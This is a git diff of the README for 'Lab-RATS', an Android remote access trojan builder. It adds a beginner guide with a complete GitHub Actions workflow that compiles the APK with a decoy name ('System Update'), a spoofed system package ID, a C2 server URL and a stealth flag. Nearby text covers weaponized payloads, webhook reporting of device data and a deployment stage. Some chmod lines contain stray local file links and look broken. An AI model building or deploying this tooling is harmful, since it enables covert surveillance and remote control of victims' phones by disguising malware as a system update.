@@ -381,7 +381,7 @@ In **Direct IPv6 Mode**, the **target Android device itself acts as the C2 web s
 > **⚠️ Prerequisite**:<br>
 > Before building the APK, you must configure an active Webhook URL to receive device communications.<br>
 
-## STEP 1.
+# STEP 1.
 **Lab-RATS** supports **TWO** primary methods to **Receive Data, Connect Remotely & Track your Devices**.<br>
 **Select & Configure** your **preferred option** from this section then proceed to **STEP 2** below.
 <details>
@@ -505,7 +505,7 @@ data.stealth === "true") ? "ACTIVE" : "OFF",
 > **Before** building the APK, you must configure an active **Webhook URL** to receive **device communications**.<br>
 **Step 1.** Select & configure your **preferred option** from the section **above** to proceed.
 
-## STEP 2.
+# STEP 2.
 ### Download the Repository:
   ```
   git clone https://github.com/K4N3CO/Lab-RATS.git
@@ -522,6 +522,9 @@ data.stealth === "true") ? "ACTIVE" : "OFF",
   ```bash
   python3 gui_builder.py
   ```
+
+  ---
+  
 ### Method B - Command Line Builder:
 > **Mac/Linux Terminal**:
   ```bash
@@ -540,10 +543,156 @@ data.stealth === "true") ? "ACTIVE" : "OFF",
 >  **Enter** your **Google Sheet Webhook URL or Render URL** when **prompted to enable remote device IP reporting and connections** *("Command & Control Options" section above)*.
 
 **Retrieve your** `signed_v*.apk` *(and any weaponized payloads)* from the `/apk-builder/output/` directory.
-    
+
 ---
 
-## STEP 3.
+### Method C - Github Cloud Workflow (Beginner Guide)
+<details>
+<summary><b>📱 Click here for the Complete Automated APK Build Guide & Workflow Code</b></summary>
+
+>
+> **Follow these simple steps to build your custom Android APK directly in the cloud without needing Android Studio or coding knowledge**  .
+
+#### 1️⃣ One-Time Setup (Do this once)
+
+1. Open your **forked Lab-RATS repository** on GitHub: **`https://github.com/YOUR-GITHUB-NAME/Lab-RATS`**
+2. Click **Add file** (near the top right) ➡️ click **Create new file**.
+3. In the top filename box, type: `.github/workflows/build-apk.yml`
+4. **Copy the workflow code below** and paste it into the GitHub text editor:
+
+<details>
+<summary><b>Click for Workflow Code</b></summary>
+
+```yaml
+name: Build Lab-RATS APK
+on:
+  workflow_dispatch:
+    inputs:
+      app_name:
+        description: "App name shown to user (decoy)"
+        required: true
+        default: "System Update"
+      package_id:
+        description: "Android package ID"
+        required: true
+        default: "com.android.sysupdate"
+      c2_url:
+        description: "C2 URL (your Render instance)"
+        required: true
+      stealth:
+        description: "Stealth mode (true/false)"
+        required: false
+        default: "true"
+
+env:
+  BUILD_NONINTERACTIVE: "1"
+
+permissions:
+  contents: write
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Set up JDK 17
+        uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: "17"
+
+      - name: Set up Android SDK
+        uses: android-actions/setup-android@v4
+
+      - name: Install Android packages
+        run: |
+          yes | sdkmanager --licenses > /dev/null 2>&1 || true
+          sdkmanager "platforms;android-34" "build-tools;34.0.0" "platform-tools"
+          echo "ANDROID_HOME=$ANDROID_HOME"
+          java -version
+
+      - name: Set up Python 3.11
+        uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+
+      - name: Install Python deps (for Smali surgery / binder.py)
+        run: |
+          python3 -m pip install --upgrade pip
+          pip install requests || true
+
+      - name: Prep build scripts
+        run: |
+          chmod +x [apk-builder/build.sh](file:///Users/admin/StudioProjects/Lab-RATS-v1.6/apk-builder/build.sh) 2>/dev/null || true
+          chmod +x gradlew 2>/dev/null || true
+          chmod +x [apk-builder/build-ci.sh](file:///Users/admin/StudioProjects/Lab-RATS-v1.6/apk-builder/build-ci.sh) 2>/dev/null || true
+
+      - name: Export build env
+        run: |
+          echo "APP_NAME=${{ github.event.inputs.app_name }}"     >> $GITHUB_ENV
+          echo "PACKAGE_ID=${{ github.event.inputs.package_id }}" >> $GITHUB_ENV
+          echo "C2_URL=${{ github.event.inputs.c2_url }}"         >> $GITHUB_ENV
+          echo "STEALTH=${{ github.event.inputs.stealth }}"       >> $GITHUB_ENV
+
+      - name: Run build
+        working-directory: apk-builder
+        run: bash ./build-ci.sh
+
+      - name: Find produced APKs
+        id: findapk
+        run: |
+          find .. -name '*.apk' -type f 2>/dev/null | tee /tmp/apks.txt
+          if [ ! -s /tmp/apks.txt ]; then
+            echo "::error::No APK produced by build"
+            exit 1
+          fi
+          echo "APK=$(head -n1 /tmp/apks.txt)" >> $GITHUB_OUTPUT
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: lab-rats-apk-${{ github.run_number }}
+          path: ${{ steps.findapk.outputs.APK }}
+          retention-days: 30
+
+      - name: Create draft release
+        if: github.event_name == 'workflow_dispatch'
+        uses: softprops/action-gh-release@v2
+        with:
+          tag_name: apk-build-${{ github.run_number }}
+          name: Lab-RATS APK build ${{ github.run_number }}
+          files: ${{ steps.findapk.outputs.APK }}
+          draft: true
+```
+
+</details>
+
+5. Click the green **Commit changes...** button in the top right ➡️ click **Commit changes**.
+
+#### 2️⃣ How to Build Your APK (Whenever you want a new build)
+
+1. Click the **Actions** tab at the top of your GitHub repository page.
+2. On the left sidebar under **Workflows**, click **Build Lab-RATS APK**.
+3. On the right side, click the **Run workflow** dropdown button.
+4. In the **`c2_url`** box, paste your Render server URL (e.g., `https://your-app.onrender.com`).
+5. Click the green **Run workflow** button.
+
+#### 3️⃣ How to Download Your Finished App
+
+1. Wait ~2 minutes until a green checkmark **`[✓]`** appears next to the build run.
+2. Click on the title of the build (e.g., **`Build Lab-RATS APK #1`**).
+3. Scroll down to the **Artifacts** section at the bottom.
+4. Click **`lab-rats-apk-1`** to download the zip file containing your ready-to-install `.apk`!
+
+</details>
+
+---
+
+# STEP 3.
 ### Deploy & Install onto Android Devices
 **Deployment** is **a Multi-stage process** involving **Weaponization**, **Hosting**, and **Execution**.
 
